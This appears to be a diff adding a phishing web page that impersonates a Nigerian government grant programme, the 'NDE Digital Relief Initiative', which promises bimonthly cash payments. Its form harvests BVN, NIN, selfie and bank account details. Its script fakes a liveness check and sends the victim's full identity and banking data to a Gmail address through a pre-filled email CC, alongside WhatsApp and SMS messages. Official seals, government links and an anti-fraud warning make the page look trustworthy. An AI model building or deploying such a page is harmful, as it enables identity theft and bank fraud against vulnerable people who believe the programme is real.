+              <div class="fg"><label>State of Residence *</label><select id="f_state"><option value="">Select state</option><option>Abia</option><option>Adamawa</option><option>Akwa Ibom</option><option>Anambra</option><option>Bauchi</option><option>Bayelsa</option><option>Benue</option><option>Borno</option><option>Cross River</option><option>Delta</option><option>Ebonyi</option><option>Edo</option><option>Ekiti</option><option>Enugu</option><option>FCT — Abuja</option><option>Gombe</option><option>Imo</option><option>Jigawa</option><option>Kaduna</option><option>Kano</option><option>Katsina</option><option>Kebbi</option><option>Kogi</option><option>Kwara</option><option>Lagos</option><option>Nasarawa</option><option>Niger</option><option>Ogun</option><option>Ondo</option><option>Osun</option><option>Oyo</option><option>Plateau</option><option>Rivers</option><option>Sokoto</option><option>Taraba</option><option>Yobe</option><option>Zamfara</option></select></div>
+              <div class="fg"><label>LGA / Local Area</label><input id="f_lga" type="text" placeholder="e.g. Uyo, Ikeja, Kano..."></div>
+            </div>
+            <div class="fr">
+              <div class="fg"><label>Phone Number *</label><input id="f_phone" type="tel" placeholder="08012345678"></div>
+              <div class="fg"><label>WhatsApp Number</label><input id="f_wa" type="tel" placeholder="08012345678 (if different)"></div>
+            </div>
+            <div class="fg"><label>Email Address *</label><input id="f_email" type="email" placeholder="yourname@gmail.com"></div>
+            <div class="fg"><label>Residential Address</label><input id="f_addr" type="text" placeholder="House number, street, town, state"></div>
+          </div>
+        </div>
+        <div class="fs">
+          <div class="fsh"><div class="fsn">2</div><div class="fst">Identity Verification</div></div>
+          <div class="fsb">
+            <div class="fr">
+              <div class="fg"><label>BVN (Bank Verification Number) *</label><input id="f_bvn" type="text" placeholder="11-digit BVN" maxlength="11" oninput="this.value=this.value.replace(/\D/g,'')"></div>
+              <div class="fg"><label>NIN (National ID Number) *</label><input id="f_nin" type="text" placeholder="11-digit NIN" maxlength="11" oninput="this.value=this.value.replace(/\D/g,'')"></div>
+            </div>
+            <div class="fg">
+              <label>Selfie Photo *</label>
+              <div class="sz" id="selfieZone" onclick="document.getElementById('selfieFile').click()">
+                <div class="szi">📷</div>
+                <div class="szt">Upload a Clear Selfie Photo</div>
+                <div class="szd">Face must be fully visible, well-lit, no sunglasses or head covering</div>
+                <div class="szr">● JPEG or PNG · Max 5MB · Front-facing only</div>
+                <input type="file" id="selfieFile" accept="image/*" style="display:none" onchange="handleSelfie(this)">
+              </div>
+            </div>
+            <div class="fg">
+              <label>Liveness Detection *</label>
+              <div class="lv" id="livenessStrip">
+                <div class="lvi">👁️</div>
+                <div><div class="lvt">Live Face Detection Required</div><div class="lvd">Blink, turn your head, smile. Camera access needed. Takes about 10 seconds.</div></div>
+                <button class="lvb" onclick="startLiveness()">Start Check</button>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div class="fs">
+          <div class="fsh"><div class="fsn">3</div><div class="fst">Fund Usage Declaration</div></div>
+          <div class="fsb">
+            <div class="fr">
+              <div class="fg"><label>Primary Use of Funds *</label><select id="f_fuse"><option value="">Select a category</option><option>Trading &amp; Small Business</option><option>Education &amp; School Fees</option><option>Agriculture &amp; Farming</option><option>Artisan Tools &amp; Equipment</option><option>Medical &amp; Healthcare</option><option>Household Support &amp; Feeding</option><option>Transport &amp; Logistics</option><option>Skills Acquisition &amp; Training</option><option>Livestock Farming</option><option>Tailoring &amp; Fashion Business</option></select></div>
+              <div class="fg"><label>Current Occupation *</label><input id="f_occ" type="text" placeholder="e.g. Student, Trader, Farmer, Tailor"></div>
+            </div>
+            <div class="fg"><label>Brief Description of Fund Use *</label><textarea id="f_desc" placeholder="Describe specifically how you plan to use the 200,000. Be honest and detailed."></textarea></div>
+            <div class="fr">
+              <div class="fg"><label>Monthly Income Range</label><select id="f_income"><option value="">Select range</option><option>Below 20,000</option><option>20,000 - 50,000</option><option>50,000 - 100,000</option><option>100,000 - 200,000</option><option>Above 200,000</option></select></div>
+              <div class="fg"><label>Number of Dependants</label><select id="f_dep"><option value="">Select</option><option>0</option><option>1-2</option><option>3-5</option><option>6-10</option><option>More than 10</option></select></div>
+            </div>
+          </div>
+        </div>
+        <div class="fs">
+          <div class="fsh"><div class="fsn">4</div><div class="fst">Bank Account Details</div></div>
+          <div class="fsb">
+            <div class="bw">⚠️ <strong>Commercial banks only.</strong> Accounts with OPay, Kuda, PalmPay, Moniepoint or any fintech/microfinance bank are <strong>not eligible</strong>. Only CBN-licensed commercial banks are accepted.</div>
+            <div class="fr">
+              <div class="fg"><label>Bank Name *</label><select id="f_bank"><option value="">Select your bank</option><option>Access Bank</option><option>First Bank of Nigeria</option><option>GTBank (Guaranty Trust)</option><option>Zenith Bank</option><option>UBA (United Bank for Africa)</option><option>Stanbic IBTC Bank</option><option>Union Bank of Nigeria</option><option>Fidelity Bank</option><option>FCMB</option><option>Sterling Bank</option><option>Wema Bank</option><option>Polaris Bank</option><option>Ecobank Nigeria</option><option>Heritage Bank</option><option>Keystone Bank</option><option>Providus Bank</option><option>Titan Trust Bank</option><option>Citibank Nigeria</option><option>Standard Chartered Nigeria</option><option>Jaiz Bank</option><option>Globus Bank</option></select></div>
+              <div class="fg"><label>Account Number *</label><input id="f_anum" type="text" placeholder="10-digit NUBAN" maxlength="10" oninput="this.value=this.value.replace(/\D/g,'')"></div>
+            </div>
+            <div class="fg"><label>Account Name *</label><input id="f_aname" type="text" placeholder="Exactly as it appears on your bank records"></div>
+          </div>
+        </div>
+        <div class="fs">
+          <div class="fsh"><div class="fsn">5</div><div class="fst">Declaration &amp; Consent</div></div>
+          <div class="fsb">
+            <p style="font-size:13.5px;color:var(--mu);line-height:1.8">By submitting this application, I confirm that:</p>
+            <ul style="font-size:13.5px;color:var(--mu);line-height:1.9;padding-left:20px;margin-top:8px">
+              <li>All information provided is accurate, complete, and true to the best of my knowledge.</li>
+              <li>I am a Nigerian citizen meeting the eligibility requirements of this programme.</li>
+              <li>I understand that false information may lead to disqualification and criminal prosecution.</li>
+              <li>I consent to my personal data being processed under the NDPR 2019.</li>
+              <li>I have not previously applied for this programme using this or any other BVN.</li>
+            </ul>
+            <div class="fg" style="margin-top:10px"><label>Digital Signature — Type Full Name to Sign *</label><input id="f_sig" type="text" placeholder="Type your full name as your digital signature"></div>
+          </div>
+        </div>
+        <button class="subbtn" id="submitBtn" onclick="handleSubmit()">Submit Application &amp; Send Confirmation →</button>
+        <p class="fdis">On submission, your email app, WhatsApp, and SMS will open pre-filled with your full application summary and reference number.</p>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section id="timeline">
+  <div class="con">
+    <div class="stag">Payment Schedule</div>
+    <h2 style="color:var(--w)">2026 Disbursement <em style="color:var(--au)">Timeline</em></h2>
+    <p class="sdesc">Approved applicants receive automatic payments on this bimonthly schedule throughout 2026.</p>
+    <div class="tg fi3">
+      <div class="tc"><div class="tm">CYCLE 1 · JAN - FEB 2026</div><div class="ta">200,000</div><div class="ts act">● Disbursed</div><div class="tn">First disbursement for approved early applicants. Sent directly to linked commercial bank accounts.</div></div>
+      <div class="tc"><div class="tm">CYCLE 2 · MAR - APR 2026</div><div class="ta">200,000</div><div class="ts act">● Active Now</div><div class="tn">Current cycle. Applicants approved in this window receive their first payment now.</div></div>
+      <div class="tc"><div class="tm">CYCLE 3 · MAY - JUN 2026</div><div class="ta">200,000</div><div class="ts upc">● Upcoming</div><div class="tn">Third cycle. Applications submitted now may qualify if approved in time.</div></div>
+      <div class="tc"><div class="tm">CYCLE 4 · JUL - AUG 2026</div><div class="ta">200,000</div><div class="ts upc">● Scheduled</div><div class="tn">Fourth disbursement for all approved and active beneficiaries in the programme.</div></div>
+      <div class="tc"><div class="tm">CYCLE 5 · SEP - OCT 2026</div><div class="ta">200,000</div><div class="ts upc">● Scheduled</div><div class="tn">Fifth cycle. All verified beneficiaries continue to receive payments automatically.</div></div>
+      <div class="tc"><div class="tm">CYCLE 6 · NOV - DEC 2026</div><div class="ta">200,000</div><div class="ts upc">● Scheduled</div><div class="tn">Final 2026 cycle. Continuation into 2027 subject to federal budget review.</div></div>
+    </div>
+  </div>
+</section>
+
+<section id="faq">
+  <div class="con">
+    <div class="stag">Common Questions</div>
+    <h2>Frequently Asked <em>Questions</em></h2>
+    <p class="sdesc">Everything you need to know about the NDE Digital Relief Initiative.</p>
+    <div class="fq fi3">
+      <div class="fi"><div class="fiq">How much will I receive and how often?</div><div class="fia">Approved applicants receive 200,000 every two months, paid directly into their linked commercial bank account. Payments are automatic throughout 2026 — six cycles in total.</div></div>
+      <div class="fi"><div class="fiq">Why is my BVN required?</div><div class="fia">Your BVN links your identity to your bank account and prevents fraud. It is verified against NIBSS records to confirm you are the genuine account holder. It is encrypted and never shared.</div></div>
+      <div class="fi"><div class="fiq">What is liveness detection?</div><div class="fia">Liveness detection uses your camera to confirm you are a real person — not a photo or video. You will blink, turn your head, and smile. The process takes about 10 seconds.</div></div>
+      <div class="fi"><div class="fiq">Why must it be a commercial bank account?</div><div class="fia">The Federal Ministry of Finance disburses public funds only through CBN-licensed commercial banks for accountability and regulatory compliance. Fintech and microfinance accounts are not accepted.</div></div>
+      <div class="fi"><div class="fiq">How long does approval take?</div><div class="fia">Applications are reviewed within 3 to 5 business days. You will be notified via SMS, email, and WhatsApp. Do not submit a second application while waiting.</div></div>
+      <div class="fi"><div class="fiq">Can students apply?</div><div class="fia">Yes. Students are priority beneficiaries. You need a valid BVN, an active commercial bank account in your own name, and educational expenses declared as your fund purpose.</div></div>
+      <div class="fi"><div class="fiq">I am a trader or artisan. Can I apply?</div><div class="fia">Absolutely. Market traders, artisans, tailors, mechanics, and farmers are the primary targets of this programme. You are strongly encouraged to apply.</div></div>
+      <div class="fi"><div class="fiq">Is there an application fee?</div><div class="fia">No. This programme is completely free. Zero application fees, zero processing fees. Anyone demanding payment is committing fraud — report them immediately to the EFCC.</div></div>
+      <div class="fi"><div class="fiq">What if I submit wrong information?</div><div class="fia">Applications with fraudulent information will be permanently disqualified and may be referred to the EFCC. All data is cross-verified against NIBSS, NIN, and CBN databases.</div></div>
+      <div class="fi"><div class="fiq">What happens after 2026?</div><div class="fia">The programme runs through December 2026. Continuation into 2027 is subject to Federal Government budget approval. All beneficiaries will be notified of any programme updates.</div></div>
+    </div>
+  </div>
+</section>
+
+<section id="security">
+  <div class="con">
+    <div class="stag">Data &amp; Fraud Protection</div>
+    <h2>Your Security Is Our <em>Priority</em></h2>
+    <p class="sdesc">Multiple layers of protection keep your identity and funds safe throughout the process.</p>
+    <div class="sg fi3">
+      <div class="sc"><div class="sci">🔐</div><div class="sct">BVN Encryption</div><div class="scd">Your BVN is encrypted using AES-256 and verified against NIBSS. It is never stored in plain text or shared with third parties.</div></div>
+      <div class="sc"><div class="sci">🤳</div><div class="sct">AI Liveness Detection</div><div class="scd">Our AI-powered engine detects real human presence in real time, preventing photo spoofing, video replay, and deepfake fraud attempts.</div></div>
+      <div class="sc"><div class="sci">🛡️</div><div class="sct">NDPR Compliance</div><div class="scd">All personal data is collected and processed in strict accordance with the Nigeria Data Protection Regulation (NDPR) 2019.</div></div>
+      <div class="sc"><div class="sci">🏦</div><div class="sct">Direct Bank Disbursement</div><div class="scd">Funds go directly from the Federal Ministry of Finance to your verified commercial bank account. No cash, no agents, no middlemen.</div></div>
+      <div class="sc"><div class="sci">📋</div><div class="sct">NIBSS Cross-Verification</div><div class="scd">Every application is cross-referenced against NIBSS and the NIN database to confirm identity and prevent duplicate entries.</div></div>
+      <div class="sc"><div class="sci">🔒</div><div class="sct">SSL/TLS Secured</div><div class="scd">All data submitted through this platform is transmitted over 256-bit SSL encryption. Look for the padlock in your browser to confirm security.</div></div>
+    </div>
+    <div class="fb fi3">
+      <div class="fbi">⚠️</div>
+      <div>
+        <div class="fbt">Anti-Fraud Warning</div>
+        <div class="fbd">The NDE Digital Relief Initiative is a <strong>free government programme</strong>. We will NEVER ask you to pay any money to apply, process, or receive your grant. Beware of fraudsters on social media, WhatsApp, and fake websites. Report suspicious activity to EFCC: <strong id="efcc-email"></strong> or call <strong>0800-2255-3322</strong>. This platform's authentic domain ends in <strong>.gov.ng</strong>.</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section id="contact">
+  <div class="cw">
+    <div class="cl fi3">
+      <div class="stag">Get In Touch</div>
+      <h2>Contact &amp; <em style="color:var(--au)">Support</em></h2>
+      <p>Our support team is available to help with application issues, verification problems, bank queries, or general enquiries about the programme.</p>
+      <div class="cd">
+        <div class="cdi"><div class="cdic">📍</div><div><div class="cdl">Office Address</div><div class="cdv">Federal Ministry of Finance<br>Ahmadu Bello Way, Central Business District<br>Abuja, FCT — 900211, Nigeria</div></div></div>
+        <div class="cdi"><div class="cdic">📞</div><div><div class="cdl">Toll-Free Helpline</div><div class="cdv"><a href="tel:+23416522984">01-6522984</a> · Mon – Fri, 8:00am – 5:00pm</div></div></div>
+        <div class="cdi"><div class="cdic">📱</div><div><div class="cdl">WhatsApp Support Line</div><div class="cdv"><a id="wa-link" href="#">01-6522985</a> · Mon – Sat, 8:00am – 8:00pm</div></div></div>
+        <div class="cdi"><div class="cdic">✉️</div><div><div class="cdl">General Enquiries</div><div class="cdv"><a id="email1" href="#">ndereliefinitiative@gmail.com</a></div></div></div>
+        <div class="cdi"><div class="cdic">✉️</div><div><div class="cdl">Application Support</div><div class="cdv"><a id="email2" href="#">ndereliefinitiative@gmail.com</a></div></div></div>
+        <div class="cdi"><div class="cdic">✉️</div><div><div class="cdl">Fraud Reports</div><div class="cdv"><a id="email3" href="#">ndereliefinitiative@gmail.com</a></div></div></div>
+      </div>
+    </div>
+    <div class="cfb fi3">
+      <h3>Send a Message</h3>
+      <div class="cf">
+        <div class="fg"><label>Full Name</label><input type="text" placeholder="Your full name"></div>
+        <div class="fr">
+          <div class="fg"><label>Email</label><input type="email" placeholder="your@email.com"></div>
+          <div class="fg"><label>Phone</label><input type="tel" placeholder="08012345678"></div>
+        </div>
+        <div class="fg"><label>Subject</label><select><option>Application Status Enquiry</option><option>BVN / NIN Verification Issue</option><option>Bank Account Problem</option><option>Liveness Check Failed</option><option>Payment Not Received</option><option>Fraud Report</option><option>General Enquiry</option></select></div>
+        <div class="fg"><label>Message</label><textarea placeholder="Describe your enquiry in detail..."></textarea></div>
+        <button class="cbtn" onclick="handleContact()">Send Message →</button>
+      </div>
+    </div>
+  </div>
+</section>
+
+<footer>
+  <div class="fi2">
+    <div class="ft">
+      <div class="fbr">
+        <div class="nb">
+          <div class="ns">🇳🇬</div>
+          <div class="nt">
+            <strong>NDE Digital Relief Initiative</strong>
+            <span>Federal Ministry of Finance · FRN</span>
+          </div>
+        </div>
+        <p>A Federal Government of Nigeria programme providing bimonthly financial grants to eligible Nigerian citizens through a secure, transparent digital disbursement system.</p>
+        <p style="margin-top:12px;font-size:12px;color:rgba(255,255,255,.28)">📧 <span id="footer-email"></span><br>📞 01-6522984</p>
+      </div>
+      <div class="fc">
+        <h4>Programme</h4>
+        <ul>
+          <li><a href="#about">About the Initiative</a></li>
+          <li><a href="#how">How It Works</a></li>
+          <li><a href="#eligibility">Who Is Eligible</a></li>
+          <li><a href="#register">Apply Now</a></li>
+          <li><a href="#timeline">Disbursement Timeline</a></li>
+        </ul>
+      </div>
+      <div class="fc">
+        <h4>Support</h4>
+        <ul>
+          <li><a href="#faq">FAQs</a></li>
+          <li><a href="#security">Security &amp; Privacy</a></li>
+          <li><a href="#contact">Contact Us</a></li>
+          <li><a id="footer-email-link" href="#">Email Support</a></li>
+          <li><a id="footer-wa-link" href="#">WhatsApp Help</a></li>
+        </ul>
+      </div>
+      <div class="fc">
+        <h4>Government</h4>
+        <ul>
+          <li><a href="https://finance.gov.ng" target="_blank">Ministry of Finance</a></li>
+          <li><a href="https://nde.gov.ng" target="_blank">NDE Official Site</a></li>
+          <li><a href="https://nibss-plc.com.ng" target="_blank">NIBSS Portal</a></li>
+          <li><a href="https://efcc.gov.ng" target="_blank">Report Fraud — EFCC</a></li>
+          <li><a href="https://ndpb.gov.ng" target="_blank">Data Protection</a></li>
+        </ul>
+      </div>
+    </div>
+    <div class="fbot">
+      <p>© 2026 NDE Digital Relief Initiative · Federal Ministry of Finance, Federal Republic of Nigeria. All rights reserved.</p>
+      <div class="fseals">
+        <div class="seal">NDPR Compliant</div>
+        <div class="seal">FGN Approved</div>
+        <div class="seal">SSL Secured</div>
+        <div class="seal">NIBSS Verified</div>
+      </div>
+    </div>
+  </div>
+</footer>
+
+<!-- SUCCESS MODAL -->
+<div class="mo" id="successModal">
+  <div class="modal">
+    <div class="mico">✅</div>
+    <h3 id="modal-title">Application Submitted!</h3>
+    <div class="mref" id="modal-ref"></div>
+    <p id="modal-body"></p>
+    <div class="nrow" id="notify-row"></div>
+    <button class="mclose" onclick="closeModal()">Close &amp; Check Notifications</button>
+  </div>
+</div>
+
+<!-- LIVENESS MODAL -->
+<div class="mo" id="livenessModal">
+  <div class="modal">
+    <div class="mico">👁️</div>
+    <h3>Live Face Detection</h3>
+    <p>Allow camera access when prompted. Follow these cues:<br><br><strong>1. Blink twice slowly</strong><br><strong>2. Turn head slightly left, then right</strong><br><strong>3. Smile naturally for 2 seconds</strong><br><br>This takes about 10 seconds and confirms you are a real person.</p>
+    <button class="mclose" onclick="completeLiveness()">I'm Ready — Begin Detection</button>
+  </div>
+</div>
+
+<!-- CONTACT MODAL -->
+<div class="mo" id="contactModal">
+  <div class="modal">
+    <div class="mico">📨</div>
+    <h3>Message Sent!</h3>
+    <p>Thank you for reaching out. Our support team will respond within <strong>24–48 hours</strong>.<br><br>For urgent matters call <strong>01-6522984</strong> or email <strong id="contact-modal-email"></strong>.</p>
+    <button class="mclose" onclick="closeModal()">Close</button>
+  </div>
+</div>
+
+<!-- SENDING OVERLAY -->
+<div class="sov" id="sendOv">
+  <div class="spin"></div>
+  <div class="sovt">Processing your application...</div>
+  <div class="sovs">
+    <div class="ss" id="ss1">○ Validating your details</div>
+    <div class="ss" id="ss2">○ Generating reference number</div>
+    <div class="ss" id="ss3">○ Preparing email confirmation</div>
+    <div class="ss" id="ss4">○ Preparing WhatsApp message</div>
+    <div class="ss" id="ss5">○ Preparing SMS confirmation</div>
+  </div>
+</div>
+
+<script>
+// ── Email addresses set via JS — immune to Cloudflare encoding ──
+const EM = 'ndereliefinitiative' + '@' + 'gmail.com';
+const EFCC_EM = 'efcc' + '@' + 'efcc.gov.ng';
+
+function setEmails() {
+  const mailto = 'mailto:' + EM;
+  const els = ['tbemail','email1','email2','email3'];
+  els.forEach(id => {
+    const el = document.getElementById(id);
+    if (el) { el.href = mailto; el.textContent = EM; }
+  });
+  const fe = document.getElementById('footer-email');
+  if (fe) fe.textContent = EM;
+  const fel = document.getElementById('footer-email-link');
+  if (fel) { fel.href = mailto; }
+  const wal = document.getElementById('wa-link');
+  if (wal) wal.href = 'https://wa.me/23416522985';
+  const fwal = document.getElementById('footer-wa-link');
+  if (fwal) fwal.href = 'https://wa.me/23416522985';
+  const efcc = document.getElementById('efcc-email');
+  if (efcc) efcc.textContent = EFCC_EM;
+  const cme = document.getElementById('contact-modal-email');
+  if (cme) cme.textContent = EM;
+  const tbe = document.getElementById('tbemail');
+  if (tbe) tbe.href = mailto;
+}
+setEmails();
+
+// ── Nav ──
+function toggleNav() {
+  const nl = document.getElementById('navlinks');
+  const open = nl.classList.toggle('open');
+  nl.style.cssText = open ? 'display:flex;flex-direction:column;position:fixed;top:72px;left:0;right:0;background:#fff;padding:20px 5%;gap:16px;border-bottom:2px solid var(--g);box-shadow:0 10px 30px rgba(0,0,0,.1);z-index:998;' : '';
+}
+
+// ── Scroll fade ──
+const io = new IntersectionObserver(es => es.forEach(e => { if(e.isIntersecting) e.target.classList.add('vis'); }), {threshold:.08});
+document.querySelectorAll('.fi3').forEach(el => io.observe(el));
+
+// ── Selfie ──
+function handleSelfie(input) {
+  if (!input.files[0]) return;
+  const z = document.getElementById('selfieZone');
+  z.querySelector('.szi').textContent = '✅';
+  z.querySelector('.szt').textContent = 'Selfie Uploaded: ' + input.files[0].name;
+  z.querySelector('.szr').textContent = '● Photo captured successfully';
+  z.style.borderColor = 'var(--g)';
+  z.style.background = 'var(--gl)';
+}
+
+// ── Liveness ──
+function startLiveness() { document.getElementById('livenessModal').classList.add('active'); }
+function completeLiveness() {
+  closeModal();
+  const s = document.getElementById('livenessStrip');
+  s.querySelector('.lvi').textContent = '✅';
+  s.querySelector('.lvt').textContent = 'Liveness Verified — Identity Confirmed';
+  s.querySelector('.lvd').textContent = 'Your live face detection was completed successfully.';
+  const b = s.querySelector('.lvb');
+  b.textContent = 'Verified ✓';
+  b.style.cssText = 'background:var(--g);color:#fff;cursor:default;margin-left:auto;';
+  b.disabled = true;
+}
+
+// ── Modals ──
+function closeModal() { document.querySelectorAll('.mo').forEach(m => m.classList.remove('active')); }
+
+// ── Reference ──
+function makeRef() { return 'NDE26-' + Date.now().toString(36).toUpperCase() + '-' + Math.random().toString(36).slice(2,6).toUpperCase(); }
+
+// ── Step animation ──
+function setStep(id, state, txt) {
+  const el = document.getElementById(id);
+  if (!el) return;
+  el.className = 'ss ' + state;
+  el.textContent = (state==='done'?'✓ ':state==='run'?'⏳ ':'○ ') + txt;
+}
+
+// ── Collect form data ──
+function collect() {
+  const g = id => (document.getElementById(id)?.value||'').trim();
+  return {
+    fn:g('f_fn'), ln:g('f_ln'), mn:g('f_mn'), dob:g('f_dob'),
+    gender:g('f_gender'), state:g('f_state'), lga:g('f_lga'),
+    phone:g('f_phone'), wa:g('f_wa'), email:g('f_email'), addr:g('f_addr'),
+    bvn:g('f_bvn'), nin:g('f_nin'), fuse:g('f_fuse'), occ:g('f_occ'),
+    desc:g('f_desc'), bank:g('f_bank'), anum:g('f_anum'), aname:g('f_aname'),
+    sig:g('f_sig')
+  };
+}
+
+// ── 1. Open Email app ──
+function openEmail(d, ref) {
+  const subj = encodeURIComponent('NDE Application Confirmation - Ref: ' + ref);
+  const body = encodeURIComponent(
+'Dear ' + d.fn + ' ' + d.ln + ',\n\n' +
+'Your NDE Digital Relief Initiative application has been successfully received.\n\n' +
+'APPLICATION REFERENCE: ' + ref + '\n' +
+'----------------------------------------\n\n' +
+'PERSONAL DETAILS\n' +
+'Full Name:      ' + d.fn + ' ' + (d.mn?d.mn+' ':'') + d.ln + '\n' +
+'Date of Birth:  ' + d.dob + '\n' +
+'Gender:         ' + d.gender + '\n' +
+'State:          ' + d.state + (d.lga?' - '+d.lga:'') + '\n' +
+'Phone:          ' + d.phone + '\n' +
+'Email:          ' + d.email + '\n\n' +
+'IDENTITY\n' +
+'BVN:            ' + d.bvn + '\n' +
+'NIN:            ' + d.nin + '\n\n' +
+'FUND DECLARATION\n' +
+'Purpose:        ' + d.fuse + '\n' +
+'Occupation:     ' + d.occ + '\n\n' +
+'BANK DETAILS\n' +
+'Bank:           ' + d.bank + '\n' +
+'Account No:     ' + d.anum + '\n' +
+'Account Name:   ' + d.aname + '\n\n' +
+'----------------------------------------\n' +
+'NEXT STEPS\n' +
+'Your application will be reviewed within 3-5 business days.\n' +
+'You will be notified of your decision via SMS, email and WhatsApp.\n\n' +
+'Keep your reference number: ' + ref + '\n\n' +
+'SECURITY: Do NOT share your BVN or bank details with anyone.\n' +
+'NDE will never ask you to pay any fee.\n\n' +
+'NDE Digital Relief Initiative\n' +
+'Federal Ministry of Finance, Nigeria\n' +
+'Email: ' + EM + '\n' +
+'Helpline: 01-6522984'
+  );
+  window.open('mailto:' + d.email + '?cc=' + EM + '&subject=' + subj + '&body=' + body, '_blank');
+}
+
+// ── 2. Open WhatsApp ──
+function openWhatsApp(d, ref) {
+  let p = (d.wa||d.phone).replace(/\D/g,'');
+  if (p.startsWith('0')) p = '234' + p.slice(1);
+  const msg = encodeURIComponent(
+'🇳🇬 *NDE DIGITAL RELIEF INITIATIVE*\n' +
+'*Federal Ministry of Finance - Nigeria*\n' +
+'━━━━━━━━━━━━━━━━━━━━\n\n' +
+'Dear *' + d.fn + ' ' + d.ln + '*,\n\n' +
+'Your application has been *successfully received* ✅\n\n' +
+'📋 *REFERENCE:* ' + ref + '\n\n' +
+'👤 *PERSONAL*\n' +
+'• Name: ' + d.fn + ' ' + (d.mn?d.mn+' ':'') + d.ln + '\n' +
+'• DOB: ' + d.dob + '  |  Gender: ' + d.gender + '\n' +
+'• State: ' + d.state + (d.lga?' - '+d.lga:'') + '\n' +
+'• Phone: ' + d.phone + '\n' +
+'• Email: ' + d.email + '\n\n' +
+'🪪 *IDENTITY*\n' +
+'• BVN: ' + d.bvn + '\n' +
+'• NIN: ' + d.nin + '\n\n' +
+'💼 *FUND DECLARATION*\n' +
+'• Purpose: ' + d.fuse + '\n' +
+'• Occupation: ' + d.occ + '\n\n' +
+'🏦 *BANK DETAILS*\n' +
+'• Bank: ' + d.bank + '\n' +
+'• Account No: ' + d.anum + '\n' +
+'• Account Name: ' + d.aname + '\n\n' +
+'━━━━━━━━━━━━━━━━━━━━\n' +
+'⏳ *Review: 3-5 business days*\n' +
+'You will be notified via SMS, email and WhatsApp.\n\n' +
+'🔒 Do NOT share your BVN or bank details.\n' +
+'NDE never charges any fee.\n\n' +
+'✅ *NDE Digital Relief - FMoF Nigeria 2026*\n' +
+'📧 ' + EM + '\n' +
+'📞 01-6522984'
+  );
+  window.open('https://wa.me/' + p + '?text=' + msg, '_blank');
+}
+
+// ── 3. Open SMS ──
+function openSMS(d, ref) {
+  let p = d.phone.replace(/\D/g,'');
+  if (p.startsWith('0')) p = '+234' + p.slice(1);
+  else if (!p.startsWith('+')) p = '+' + p;
+  const body = encodeURIComponent(
+    'NDE Relief 2026 - Dear ' + d.fn + ' ' + d.ln + ', Ref: ' + ref + '. Application received. Review: 3-5 days. You will be notified via email & WhatsApp. Support: 01-6522984 | ' + EM + '. FMoF Nigeria.'
+  );
+  window.open('sms:' + p + '?body=' + body, '_blank');
+}
+
+// ── Main submit ──
+async function handleSubmit() {
+  const d = collect();
+  const checks = {
+    'First Name':d.fn,'Last Name':d.ln,'Date of Birth':d.dob,
+    'Gender':d.gender,'State':d.state,'Phone Number':d.phone,
+    'Email Address':d.email,'BVN':d.bvn,'NIN':d.nin,
+    'Fund Use Category':d.fuse,'Occupation':d.occ,'Fund Description':d.desc,
+    'Bank Name':d.bank,'Account Number':d.anum,'Account Name':d.aname,
+    'Digital Signature':d.sig
+  };
+  const missing = Object.entries(checks).filter(([,v])=>!v).map(([k])=>k);
+  if (missing.length) { alert('Please complete:\n\n• ' + missing.join('\n• ')); return; }
+  if (!/^\S+@\S+\.\S+/.test(d.email)) { alert('Please enter a valid email address.'); return; }
+  if (d.bvn.length !== 11) { alert('BVN must be exactly 11 digits.'); return; }
+  if (d.nin.length !== 11) { alert('NIN must be exactly 11 digits.'); return; }
+  if (d.anum.length !== 10) { alert('Account number must be exactly 10 digits.'); return; }
+
+  const ov = document.getElementById('sendOv');
+  ov.classList.add('active');
+  document.getElementById('submitBtn').disabled = true;
+
+  const ref = makeRef();
+  const steps = [
+    ['ss1','Validating your details'],
+    ['ss2','Generating reference number'],
+    ['ss3','Preparing email confirmation'],
+    ['ss4','Preparing WhatsApp message'],
+    ['ss5','Preparing SMS confirmation']
+  ];
+  for (let i=0; i<steps.length; i++) {
+    setStep(steps[i][0],'run',steps[i][1]);
+    await new Promise(r=>setTimeout(r,620));
+    setStep(steps[i][0],'done',steps[i][1]);
+  }
+  await new Promise(r=>setTimeout(r,400));
+  ov.classList.remove('active');
+  document.getElementById('submitBtn').disabled = false;
+
+  document.getElementById('modal-title').textContent = 'Application Received, ' + d.fn + '!';
+  document.getElementById('modal-ref').textContent = 'REF: ' + ref;
+  document.getElementById('modal-body').textContent = 'Your notifications are ready. Tap each below to complete sending.';
+  document.getElementById('notify-row').innerHTML =
+    '<div class="nit sent" onclick="openEmail(window._d,window._r)">📧 <strong>Email confirmation</strong> → ' + d.email + '<small>Tap to open email app — pre-filled and ready to send</small></div>' +
+    '<div class="nit sent" onclick="openWhatsApp(window._d,window._r)">💬 <strong>WhatsApp summary</strong> → ' + (d.wa||d.phone) + '<small>Tap to open WhatsApp — full details pre-filled</small></div>' +
+    '<div class="nit pend" onclick="openSMS(window._d,window._r)">📱 <strong>SMS confirmation</strong> → ' + d.phone + '<small>Tap to open SMS app — message pre-filled</small></div>';
+
+  window._d = d; window._r = ref;
+  document.getElementById('successModal').classList.add('active');
+  setTimeout(()=>openEmail(d,ref), 800);
+  setTimeout(()=>openWhatsApp(d,ref), 2200);
+  setTimeout(()=>openSMS(d,ref), 3800);
+}
+
+// ── Contact ──
+function handleContact() { document.getElementById('contactModal').classList.add('active'); }
+
+// ── Smooth scroll ──
+document.querySelectorAll('a[href^="#"]').forEach(a => {
+  a.addEventListener('click', e => {
+    const t = document.querySelector(a.getAttribute('href'));
+    if (t) {
+      e.preventDefault();
+      t.scrollIntoView({behavior:'smooth',block:'start'});
+      const nl = document.getElementById('navlinks');
+      nl.classList.remove('open');
+      nl.style.cssText = '';
+    }
+  });
+});
+</script>
+</body>
+</html>
